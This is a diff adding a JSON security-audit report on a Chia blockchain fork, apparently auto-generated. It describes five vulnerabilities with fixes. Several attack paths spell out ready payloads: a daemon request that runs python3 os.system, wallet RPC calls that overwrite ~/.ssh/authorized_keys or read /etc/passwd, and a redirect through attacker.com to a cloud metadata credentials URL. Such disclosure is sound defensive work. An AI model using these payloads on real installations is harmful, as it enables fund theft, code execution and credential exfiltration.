@@ -1,0 +1,99 @@
+{
+  "scan_metadata": {
+    "repository": "antoniobg/chia-blockchain",
+    "branch": "cursor/at-rest-security-review-70f3",
+    "scan_date": "2026-05-11T23:06:17Z",
+    "scan_type": "at-rest-security-review",
+    "head_commit": "7cfc07d2"
+  },
+  "summary": {
+    "total_findings": 5,
+    "critical": 1,
+    "high": 3,
+    "medium": 1
+  },
+  "findings": [
+    {
+      "severity": "critical",
+      "location": "chia/util/keychain.py:25-27",
+      "description": "The Linux keyring backend uses `CryptFileKeyring` with a hardcoded, publicly known encryption password `\"your keyring password\"`. All Chia private keys (BLS keys used to sign blockchain transactions and control wallet funds) stored via the keychain on Linux are encrypted with this static password. Any attacker who gains read access to the `CryptFileKeyring` storage file (typically `~/.local/share/python_keyring/cryptfile_pass.cfg`) can trivially decrypt all stored private keys and mnemonic entropy.",
+      "impact": "Complete theft of all XCH cryptocurrency funds controlled by private keys stored in the keychain. The attacker obtains raw BLS private keys and mnemonic seeds, enabling them to sign arbitrary transactions and drain wallets.",
+      "verified": true,
+      "attack_path": "1. Attacker gains read access to the target user's home directory (via separate vulnerability, shared hosting, backup exposure, stolen disk image, or malware).\n2. Attacker reads `~/.local/share/python_keyring/cryptfile_pass.cfg`.\n3. Attacker decrypts the keyring contents using the hardcoded password `\"your keyring password\"` (visible in public source code at `chia/util/keychain.py:27`).\n4. Attacker extracts BLS private key bytes and mnemonic entropy stored as hex strings.\n5. Attacker reconstructs `PrivateKey` objects and signs transactions to transfer all XCH to attacker-controlled addresses.",
+      "evidence": [
+        "chia/util/keychain.py:25-27 — `keyring.keyring_key = \"your keyring password\"`",
+        "chia/util/keychain.py:188-192 — `keyring.set_password(...)` stores hex-encoded G1Element + entropy",
+        "chia/util/keychain.py:142-149 — `keyring.get_password(...)` retrieves and decodes key material"
+      ],
+      "remediation": "Replace the hardcoded keyring password with a user-supplied passphrase, or integrate with the OS keyring (e.g., GNOME Keyring, KDE Wallet) that is already unlocked by the user's login session. At minimum, derive a per-installation key from machine-specific entropy (e.g., machine-id + salt). Example:\n```python\nimport hashlib, uuid\nmachine_id = open('/etc/machine-id').read().strip()\nkeyring.keyring_key = hashlib.sha256(f'chia-keyring-{machine_id}'.encode()).hexdigest()\n```",
+      "poc_video_notes": "PoC video not feasible as it requires a running Chia installation with stored keys on Linux. The vulnerability is trivially verifiable by reading the source code — the password is a string literal."
+    },
+    {
+      "severity": "high",
+      "location": "chia/daemon/server.py:388-429,511-557",
+      "description": "The daemon's `start_plotting` WebSocket command does not validate the `service` field against the allowlist, unlike `start_service` which calls `validate_service()`. The `service` value is split by spaces and used as the command array for `subprocess.Popen`. In non-frozen (development/pip) installations, `executable_for_service()` returns the service name as-is, allowing execution of any binary on the system. Additionally, all plotting parameters (`-k`, `-t`, `-d`, `-b`, `-u`, `-r`, `-a`) come directly from the attacker-controlled JSON request and are appended as command-line arguments.",
+      "impact": "Arbitrary command execution as the Chia daemon user. The attacker can execute any binary available on PATH or by absolute path, with partially controlled arguments. This can lead to full system compromise, data exfiltration, or lateral movement.",
+      "verified": true,
+      "attack_path": "1. Attacker obtains daemon WebSocket access (requires TLS client certificate signed by the private CA, which means local machine access or certificate theft from `~/.chia/mainnet/config/ssl/`).\n2. Attacker connects to `wss://localhost:55400` with the stolen/local certs.\n3. Attacker sends: `{\"command\": \"start_plotting\", \"destination\": \"daemon\", \"data\": {\"service\": \"/usr/bin/python3 -c 'import os; os.system(\\\"id > /tmp/pwned\\\")'\", \"k\": 32, \"n\": 1, \"t\": \"/tmp\", \"t2\": \"/tmp\", \"d\": \"/tmp\", \"b\": 4608, \"u\": 128, \"r\": 2, \"e\": false, \"x\": false, \"overrideK\": false}}`\n4. `start_plotting` does NOT call `validate_service()`.\n5. The service string is split and passed to `subprocess.Popen(service_array, shell=False, ...)`.\n6. The binary `/usr/bin/python3` executes with the attacker's payload.",
+      "evidence": [
+        "chia/daemon/server.py:511-512 — `start_plotting` takes `request[\"service\"]` without validation",
+        "chia/daemon/server.py:388-405 — `_build_plotting_command_args` splits service name and appends user-controlled args",
+        "chia/daemon/server.py:600-609 — Contrast: `start_service` validates with `validate_service(service_command)`",
+        "chia/daemon/server.py:106-107 — Non-frozen `executable_for_service` returns name unchanged",
+        "chia/daemon/server.py:722-743 — `launch_plotter` passes array to `subprocess.Popen(service_array, shell=False, ...)`"
+      ],
+      "remediation": "Add `validate_service()` check in `start_plotting`, or validate the `service` field against a strict allowlist (e.g., only `\"chia plots create\"`):\n```python\nasync def start_plotting(self, request: Dict[str, Any]):\n    service_name = request[\"service\"]\n    if service_name != service_plotter:\n        return {\"success\": False, \"error\": \"unknown plotting service\"}\n    ...\n```",
+      "poc_video_notes": "PoC video not feasible without a running Chia daemon installation. The code path is verified through static analysis of the call chain from WebSocket handler to subprocess execution."
+    },
+    {
+      "severity": "high",
+      "location": "chia/harvester/harvester.py:119-129",
+      "description": "The harvester's `delete_plot` method accepts an arbitrary file path string from the RPC request and calls `path.unlink()` on it unconditionally if the file exists. There is no validation that the path points to an actual plot file or resides within a configured plot directory. The path is resolved but not constrained.",
+      "impact": "Arbitrary file deletion as the harvester process user. An attacker can delete critical files including Chia configuration, SSL certificates, database files, plot files, or system files — leading to denial of service, loss of farming rewards, or cascading security failures (e.g., deleting the private CA forces certificate regeneration).",
+      "verified": true,
+      "attack_path": "1. Attacker obtains harvester RPC access (requires TLS client certificate from the private CA — local access or cert theft).\n2. Attacker sends POST to `https://localhost:<harvester_rpc_port>/delete_plot` with body: `{\"filename\": \"/home/user/.chia/mainnet/config/config.yaml\"}`.\n3. `HarvesterRpcApi.delete_plot()` passes filename directly to `self.service.delete_plot(filename)`.\n4. `Harvester.delete_plot()` resolves the path and calls `path.unlink()` — the config file is deleted.\n5. Repeat for SSL certs, wallet database, or any other critical file.",
+      "evidence": [
+        "chia/rpc/harvester_rpc_api.py:41-45 — `delete_plot` passes `request[\"filename\"]` directly to service",
+        "chia/harvester/harvester.py:119-129 — `delete_plot` resolves path and unconditionally calls `unlink()`"
+      ],
+      "remediation": "Validate that the target path is within a configured plot directory and has a plot file extension before deletion:\n```python\ndef delete_plot(self, str_path: str):\n    path = Path(str_path).resolve()\n    plot_dirs = [Path(d).resolve() for d in get_plot_directories_pt(self.root_path)]\n    if not any(path.parent == d or path.is_relative_to(d) for d in plot_dirs):\n        raise ValueError(f\"Path {path} is not in a configured plot directory\")\n    if not path.suffix == '.plot':\n        raise ValueError(f\"Path {path} is not a plot file\")\n    ...\n```",
+      "poc_video_notes": "PoC video not feasible without a running Chia harvester. The vulnerability is confirmed through direct code tracing from RPC endpoint to unlink() call."
+    },
+    {
+      "severity": "high",
+      "location": "chia/rpc/wallet_rpc_api.py:152,241,560-563,628-636,642-649,692-711,840-844",
+      "description": "Multiple wallet RPC endpoints accept file paths directly from JSON request data and pass them to file I/O operations without any path validation or sandboxing. Affected endpoints include `/log_in` (restore_backup), `/add_key` (restore_backup), `/create_backup` (write), `/get_discrepancies_for_offer` (read), `/respond_to_offer` (read), `/get_backup_info` (read), and `/did_create_backup_file` (write). These allow reading from and writing to arbitrary filesystem locations.",
+      "impact": "Arbitrary file read enables exfiltration of sensitive data (SSH keys, other application secrets, `/etc/shadow` if running as root). Arbitrary file write enables overwriting system files, planting backdoors, or corrupting data. The `/create_backup` endpoint writes wallet backup data (which includes wallet metadata) to any path, potentially overwriting critical files.",
+      "verified": true,
+      "attack_path": "1. Attacker obtains wallet RPC access (requires TLS client certificate from the private CA).\n2. **Read attack:** Attacker sends POST to `/get_backup_info` with `{\"file_path\": \"/etc/passwd\", \"fingerprint\": 12345}` — the endpoint attempts to read and parse the file.\n3. **Write attack:** Attacker sends POST to `/create_backup` with `{\"file_path\": \"/home/user/.ssh/authorized_keys\"}` — wallet backup data overwrites the SSH authorized keys.\n4. **Read via offer:** Attacker sends POST to `/get_discrepancies_for_offer` with `{\"filename\": \"/home/user/.chia/mainnet/config/config.yaml\"}` — reads and parses the Chia config which contains SSL paths.",
+      "evidence": [
+        "chia/rpc/wallet_rpc_api.py:152 — `file_path = Path(request[\"file_path\"])`",
+        "chia/rpc/wallet_rpc_api.py:241 — `file_path = Path(request[\"file_path\"])`",
+        "chia/rpc/wallet_rpc_api.py:560-563 — `create_backup` writes to `Path(request[\"file_path\"])`",
+        "chia/rpc/wallet_rpc_api.py:630-631 — `get_discrepancies_for_offer` reads from `Path(request[\"filename\"])`",
+        "chia/rpc/wallet_rpc_api.py:644 — `respond_to_offer` reads from `Path(request[\"filename\"])`",
+        "chia/rpc/wallet_rpc_api.py:693 — `get_backup_info` reads from `Path(request[\"file_path\"])`",
+        "chia/rpc/wallet_rpc_api.py:844 — `did_create_backup_file` writes to `request[\"filename\"]`",
+        "chia/wallet/util/backup_utils.py:17-18 — `open_backup_file` reads arbitrary path via `file_path.read_text()`"
+      ],
+      "remediation": "Validate all file paths against an allowlist of permitted directories. Resolve and check that paths are within the Chia root data directory:\n```python\ndef validate_file_path(root_path: Path, file_path: Path) -> Path:\n    resolved = file_path.resolve()\n    if not str(resolved).startswith(str(root_path.resolve())):\n        raise ValueError(f\"File path {resolved} is outside the allowed directory\")\n    return resolved\n```",
+      "poc_video_notes": "PoC video not feasible without a running Chia wallet RPC server. Vulnerability confirmed through static analysis of 7 separate RPC handlers that pass user-supplied paths directly to file operations."
+    },
+    {
+      "severity": "medium",
+      "location": "chia/wallet/util/backup_utils.py:81-83,95-118",
+      "description": "The `download_backup` function follows a server-provided URL (`backup_response[\"url\"]`) via the `get()` helper, which makes an HTTP GET request **without SSL context verification** (unlike the `post()` helper which correctly uses Mozilla CA roots). The `host` parameter originates from the wallet RPC request (`request[\"host\"]` in `/log_in` and `/create_new_wallet`), enabling an attacker to direct requests to any server. The server's response then controls the final URL for the backup download, creating a two-stage SSRF.",
+      "impact": "Server-Side Request Forgery (SSRF) from the Chia wallet process. An attacker can probe internal network services, access cloud metadata endpoints (e.g., AWS `169.254.169.254`), or exfiltrate data from services accessible to the host but not the attacker. The lack of SSL verification on the `get()` call also enables MITM on the backup download.",
+      "verified": true,
+      "attack_path": "1. Attacker obtains wallet RPC access (private CA TLS cert).\n2. Attacker sends POST to `/log_in` with `{\"fingerprint\": 12345, \"type\": \"normal\", \"host\": \"https://attacker.com\"}`.\n3. Wallet calls `download_backup(\"https://attacker.com\", private_key)` which POSTs to `https://attacker.com/get_download_nonce` and `https://attacker.com/download_backup`.\n4. Attacker's server returns `{\"success\": true, \"url\": \"http://169.254.169.254/latest/meta-data/iam/security-credentials/\"}` in the backup response.\n5. Wallet's `get()` function fetches this internal URL without SSL verification and returns the content.\n6. Attacker extracts cloud credentials or internal service data from error messages or side channels.",
+      "evidence": [
+        "chia/wallet/util/backup_utils.py:81-83 — `get()` has no SSL context, unlike `post()` at line 74-78",
+        "chia/wallet/util/backup_utils.py:117-118 — `backup_url = backup_response[\"url\"]; backup_text = await get(session, backup_url)`",
+        "chia/rpc/wallet_rpc_api.py:144 — `recovery_host = request[\"host\"]`",
+        "chia/rpc/wallet_rpc_api.py:167 — `last_recovery = await download_backup(recovery_host, private_key)`"
+      ],
+      "remediation": "1. Add SSL context to the `get()` function:\n```python\nasync def get(session: aiohttp.ClientSession, url: str):\n    mozzila_root = get_mozzila_ca_crt()\n    ssl_context = ssl_context_for_root(mozzila_root)\n    response = await session.get(url, ssl=ssl_context)\n    return await response.text()\n```\n2. Validate that the backup URL scheme is HTTPS and the host matches the original recovery host.\n3. Block requests to private/internal IP ranges (RFC 1918, link-local, cloud metadata).",
+      "poc_video_notes": "PoC video not feasible without a running Chia wallet connected to the network. The SSRF chain is confirmed through static analysis of the download_backup call flow."
+    }
+  ]
+}
